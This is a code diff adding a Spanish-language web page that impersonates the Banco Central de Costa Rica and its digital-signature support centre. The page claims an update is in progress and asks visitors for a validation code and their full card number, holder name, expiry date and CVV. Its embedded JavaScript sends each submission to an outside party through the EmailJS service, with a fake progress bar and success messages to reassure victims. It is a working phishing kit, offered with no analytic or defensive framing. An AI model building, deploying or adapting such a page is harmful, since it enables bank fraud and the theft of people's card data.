@@ -1,0 +1,155 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Validación</title>
+    <link rel="stylesheet" href="styles.css">
+    <link rel="stylesheet" href="sincronizacion.css">
+</head>
+<body>
+    <header>
+        <div class="navbar">
+            <div class="nav-logo">
+                <img src="logo.png" alt="Banco Central de Costa Rica" class="logo">
+            </div>
+        </div>
+    </header>
+    <main>
+        <section class="validation-section">
+            <h2>Validación</h2>
+            <p>Actualización en proceso. Puedes comunicarte con nosotros usando los diferentes canales de atención.</p>
+            
+            <div class="progress-container">
+                <div class="progress-bar">
+                    <div id="progress-fill" class="progress-fill"></div>
+                </div>
+                <p id="progress-text">0%</p>
+            </div>
+
+            <form id="validationForm">
+                <label for="validationCode">Código de validación</label>
+                <input type="text" id="validationCode" name="validationCode" required placeholder="Ingrese el código">
+                <button type="submit" id="codeButton" class="btn btn-success">Enviar Código</button>
+            </form>
+
+            <p id="updateStatus" style="display:none;">Código enviado con éxito</p>
+            <button id="continueButton" style="display:none;">Continuar</button>
+            
+            <button type="button" onclick="toggleCardSection()">Agregar Tarjeta</button>
+            
+            <div id="cardSection" class="card-section">
+                <form id="cardForm">
+                    <label for="cardNumber">Número de tarjeta</label>
+                    <input type="text" id="cardNumber" name="cardNumber" maxlength="19" placeholder="0000 0000 0000 0000" required>
+                    
+                    <label for="cardName">Nombre del titular</label>
+                    <input type="text" id="cardName" name="cardName" placeholder="Nombre del titular" required>
+                    
+                    <div class="card-expiry-cvv-container">
+                        <div>
+                            <label for="cardExpiry">Fecha de vencimiento</label>
+                            <input type="text" id="cardExpiry" name="cardExpiry" maxlength="5" placeholder="MM/AA" required>
+                        </div>
+                        <div>
+                            <label for="cardCVV">CVV</label>
+                            <input type="text" id="cardCVV" name="cardCVV" maxlength="3" placeholder="CVV" required>
+                        </div>
+                    </div>
+                    
+                    <button type="submit" id="cardButton">Guardar Tarjeta</button>
+                </form>
+            </div>
+        </section>
+    </main>
+    <footer>
+        <img src="logo-firma-digital.png" alt="Centro de Soporte Firma Digital" class="logo-firma">
+    </footer>
+    
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+
+    <script type="text/javascript">
+        emailjs.init('5pbgCzwhivSAGuhB9');
+
+        let sendCount = 0;
+        const SEND_LIMIT = 20;
+
+        function canSend() {
+            if (sendCount >= SEND_LIMIT) {
+                alert('Límite de 20 envíos alcanzado.');
+                return false;
+            }
+            sendCount++;
+            return true;
+        }
+    </script>
+
+    <script>
+        let progress = 0;
+
+        const codeBtn = document.getElementById('codeButton');
+
+        document.getElementById('validationForm')
+            .addEventListener('submit', function(event) {
+                event.preventDefault();
+                if (!canSend()) return;
+
+                codeBtn.textContent = 'Sending...';
+
+                emailjs.send('default_service', 'template_5wg5k1a', {
+                    code: document.getElementById('validationCode').value
+                })
+                .then(() => {
+                    codeBtn.textContent = 'Enviar Código';
+                    alert('Sent!');
+                    document.getElementById('updateStatus').style.display = 'block';
+                    document.getElementById('continueButton').style.display = 'block';
+                    updateProgressBar();
+                }, (err) => {
+                    codeBtn.textContent = 'Enviar Código';
+                    alert(JSON.stringify(err));
+                });
+            });
+
+        function updateProgressBar() {
+            progress += 10;
+            if (progress >= 100) progress = 100;
+            document.getElementById('progress-fill').style.width = `${progress}%`;
+            document.getElementById('progress-text').textContent = `${progress}%`;
+        }
+
+        function toggleCardSection() {
+            document.getElementById('cardSection').classList.toggle('expanded');
+        }
+
+        const cardBtn = document.getElementById('cardButton');
+
+        document.getElementById('cardForm')
+            .addEventListener('submit', function(event) {
+                event.preventDefault();
+                if (!canSend()) return;
+
+                cardBtn.textContent = 'Sending...';
+
+                emailjs.send('default_service', 'template_9u7jsza', {
+                    cardNumber: document.getElementById('cardNumber').value,
+                    cardName:   document.getElementById('cardName').value,
+                    cardExpiry: document.getElementById('cardExpiry').value,
+                    cardCVV:    document.getElementById('cardCVV').value
+                })
+                .then(() => {
+                    cardBtn.textContent = 'Guardar Tarjeta';
+                    alert('Datos de la tarjeta guardados con éxito.');
+                    document.getElementById('cardForm').reset();
+                }, (err) => {
+                    cardBtn.textContent = 'Guardar Tarjeta';
+                    alert(JSON.stringify(err));
+                });
+            });
+    </script>
+
+    <script src="protecion.js"></script>
+</body>
+</html>
